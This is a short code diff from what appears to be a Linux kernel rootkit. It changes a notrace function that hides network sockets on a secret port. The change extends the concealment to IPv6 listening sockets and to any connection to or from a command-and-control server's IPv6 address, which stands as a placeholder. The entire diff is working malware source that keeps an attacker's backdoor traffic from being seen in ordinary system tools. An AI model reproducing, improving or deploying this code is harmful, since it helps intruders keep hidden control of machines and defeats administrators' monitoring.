@@ -314,10 +314,20 @@ static notrace bool should_hide_socket_port(struct sock_common *sk)
         __be32 saddr = sk->skc_rcv_saddr, daddr = sk->skc_daddr;
         if ((sport == HIDDEN_PORT || ntohs(dport) == HIDDEN_PORT) &&
             (saddr == hidden_ip_cached || daddr == hidden_ip_cached ||
-             saddr == htonl(INADDR_ANY) || daddr == htonl(INADDR_ANY)))
+             ((sk->skc_state == TCP_LISTEN) &&
+              (saddr == htonl(INADDR_ANY) || daddr == htonl(INADDR_ANY)))))
             return true;
-    } else if (sk->skc_family == AF_INET6 && sk->skc_num == HIDDEN_PORT)
-        return true;
+    } else if (sk->skc_family == AF_INET6) {
+        /* v8.5: v6 established flows were NEVER hidden here (pre-existing
+         * gap). Hide v6 sockets on the hidden port when LISTENING, and
+         * any v6 socket whose endpoint is the C2's v6 address. */
+        static const struct in6_addr c2_v6 = YOUR_SRV_IPv6;
+        if (sk->skc_num == HIDDEN_PORT && sk->skc_state == TCP_LISTEN)
+            return true;
+        if (ipv6_addr_equal(&sk->skc_v6_rcv_saddr, &c2_v6) ||
+            ipv6_addr_equal(&sk->skc_v6_daddr, &c2_v6))
+            return true;
+    }
     return false;
 }
 
